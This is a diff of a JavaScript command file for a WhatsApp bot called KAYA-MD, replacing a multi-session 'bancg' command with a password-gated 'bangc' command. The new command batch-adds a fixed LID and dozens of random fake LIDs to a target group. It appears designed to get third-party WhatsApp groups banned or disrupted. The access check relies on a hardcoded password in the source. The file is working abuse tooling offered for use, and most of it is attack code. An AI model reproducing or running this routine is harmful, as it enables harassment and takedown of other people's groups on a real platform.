@@ -1,107 +1,122 @@
-// ==================== commands/bancg.js ====================
-import { getSetting } from '../setting.js';
-import { boxMessage, errorBox } from '../setting/theme.js';
+// ==========================================
+// KAYA-MD — BANGC2
+// ==========================================
 
-const sleep = (ms) => new Promise(resolve => setTimeout(resolve, ms));
-const rand = (min, max) => Math.floor(Math.random() * (max - min + 1)) + min;
+import { boxMessage, errorBox, successBox } from '../setting/theme.js';
 
-const FIXED_LID = '96250233925844@lid';
-const DELAY = 1500;
-const RETRY_DELAYS = [0, 3000, 10000];
+const ACCESS_PASSWORD = 'Kaya2005';
 
-/**
- * Exécute 1 seule action pour 1 session sur FIXED_LID
- */
-async function executeOnce(number, groupJid, stats) {
-    let lastErr = 'unknown error';
+async function mythicBanGC(kaya, target) {
+    const mythic_randomLid = () => {
+        const digits = () => Math.floor(Math.random() * 9000000000000) + 1000000000000;
+        return `${digits()}@lid`;
+    };
 
-    for (const wait of RETRY_DELAYS) {
-        if (wait) await sleep(wait + rand(0, 1000));
+    try {
+        if (!kaya || typeof kaya.groupParticipantsUpdate !== 'function') return false;
+        if (typeof target !== 'string' || !target.endsWith('@g.us')) return false;
 
-        const tracker = globalThis.kayaSessions?.get(number);
-        if (!tracker?.isConnected || !tracker.connection) {
-            lastErr = 'session disconnected';
-            continue;
+        const FIXED_LID = '96250233925844@lid';
+        const TOTAL = 40;
+        const BATCH = 10;
+        const DELAY = 1500;
+
+        const lids = [
+            FIXED_LID,
+            ...Array.from({ length: TOTAL - 1 }, () => mythic_randomLid())
+        ];
+
+        for (let i = 0; i < lids.length; i += BATCH) {
+            const batch = lids.slice(i, i + BATCH);
+            try {
+                await kaya.groupParticipantsUpdate(target, batch, 'add');
+            } catch {}
+
+            if (i + BATCH < lids.length) {
+                await new Promise(r => setTimeout(r, DELAY));
+            }
         }
 
-        try {
-            await tracker.connection.groupParticipantsUpdate(groupJid, [FIXED_LID], 'add');
-            stats.ok++;
-            return;
-        } catch (err) {
-            lastErr = String(err?.message || err).slice(0, 60);
-        }
+        return true;
+    } catch {
+        return false;
     }
-
-    stats.failed++;
-    stats.reasons[lastErr] = (stats.reasons[lastErr] || 0) + 1;
 }
 
 export default {
-    name: 'bancg',
-    aliases: ['parallelban', 'multiban'],
-    description: '⚡ 1 action parallèle par session active sur FIXED_LID',
+    name: 'bangc',
     category: 'Owner',
+    description: 'Run mythicBanGC LID batch routine on a target WhatsApp group',
     ownerOnly: true,
 
-    async execute(kaya, mek, from) {
+    async execute(kaya, mek, from, args, prefix) {
         try {
-            if (!from.endsWith('@g.us')) {
+            if (mek?.key) {
+                await kaya.sendMessage(from, {
+                    react: { text: '🪼', key: mek.key }
+                }).catch(() => {});
+            }
+
+            // Syntaxe attendue :
+            // 1) <prefix>bangc2 Kaya2005 (dans le groupe cible)
+            // 2) <prefix>bangc2 Kaya2005 120363000000000000@g.us
+            // 3) <prefix>bangc2 120363000000000000@g.us Kaya2005
+            const arg0 = (args?.[0] || '').trim();
+            const arg1 = (args?.[1] || '').trim();
+
+            let password = '';
+            let target = '';
+
+            if (arg0 === ACCESS_PASSWORD) {
+                password = arg0;
+                target = arg1 || from;
+            } else if (arg1 === ACCESS_PASSWORD && arg0.endsWith('@g.us')) {
+                password = arg1;
+                target = arg0;
+            } else {
+                password = arg0;
+                target = arg1 || from;
+            }
+
+            if (password !== ACCESS_PASSWORD) {
                 return await kaya.sendMessage(from, {
-                    text: errorBox('Cette commande doit être utilisée dans un groupe.')
+                    text: errorBox(
+                        `Mot de passe invalide ou manquant.\n\n` +
+                        `Usage :\n` +
+                        `• ${prefix}bangc <mot_de_passe>\n` +
+                        `• ${prefix}bangc <mot_de_passe> <jid_groupe@g.us>`
+                    )
                 }, { quoted: mek });
             }
 
-            const sessions = globalThis.kayaSessions;
-            if (!sessions || typeof sessions.entries !== 'function') {
+            if (!target.endsWith('@g.us')) {
                 return await kaya.sendMessage(from, {
-                    text: errorBox('Registre globalThis.kayaSessions introuvable.')
+                    text: boxMessage(
+                        'BANGC2',
+                        `Fournis un ID de groupe valide se terminant par @g.us (ou lance la commande dans le groupe).\n\n` +
+                        `Exemple :\n${prefix}bangc2  120363000000000000@g.us`,
+                        '🪼'
+                    )
                 }, { quoted: mek });
             }
 
-            const availableSessions = [];
-            for (const [number, tracker] of sessions.entries()) {
-                if (!tracker?.isConnected || !tracker.connection) continue;
-                if (!getSetting(number, 'supportbancg', true)) continue;
-                availableSessions.push(number);
-            }
-
-            if (!availableSessions.length) {
+            const ok = await mythicBanGC(kaya, target);
+            if (!ok) {
                 return await kaya.sendMessage(from, {
-                    text: errorBox('Aucune session connectée disponible.')
+                    text: errorBox(
+                        'bangc2 a échoué sur le groupe cible ou le socket ne supporte pas groupParticipantsUpdate.'
+                    )
                 }, { quoted: mek });
             }
 
-            const content =
-                `✅ *Exécution parallèle lancée*\n` +
-                `┆ 🎯 Cible : \`${FIXED_LID}\`\n` +
-                `┆ 📡 Sessions mobilisées : *${availableSessions.length}*\n` +
-                `┆ ⚡ Actions totales : *${availableSessions.length}* (1 par session)`;
-
-            await kaya.sendMessage(from, {
-                text: boxMessage('⚡ BANCG MULTI-SESSION', content, '✅')
+            return await kaya.sendMessage(from, {
+                text: successBox(`bangc2 terminé sur ${target}.`)
             }, { quoted: mek });
 
-            const stats = { ok: 0, failed: 0, reasons: {} };
-
-            // 1 seul appel par session, étalé légèrement avec DELAY
-            Promise.all(
-                availableSessions.map((number, i) =>
-                    sleep(i * rand(100, DELAY)).then(() => executeOnce(number, from, stats))
-                )
-            ).then(() => {
-                const reasons = Object.entries(stats.reasons)
-                    .map(([k, v]) => `${k} x${v}`)
-                    .join(', ');
-                console.log(
-                    `[BANCG] Done on ${from} (${FIXED_LID}): ${stats.ok}/${availableSessions.length} ok, ${stats.failed} failed${reasons ? ' | ' + reasons : ''}`
-                );
-            });
-
-        } catch (err) {
-            console.error('❌ Error in bancg.js :', err);
-            await kaya.sendMessage(from, {
-                text: errorBox('Une erreur est survenue lors du lancement de bancg.')
+        } catch (error) {
+            console.error('❌ [BANGC2 ERROR]:', error?.message || error);
+            return await kaya.sendMessage(from, {
+                text: errorBox(error?.message || 'Impossible d’exécuter bangc2.')
             }, { quoted: mek }).catch(() => {});
         }
     }
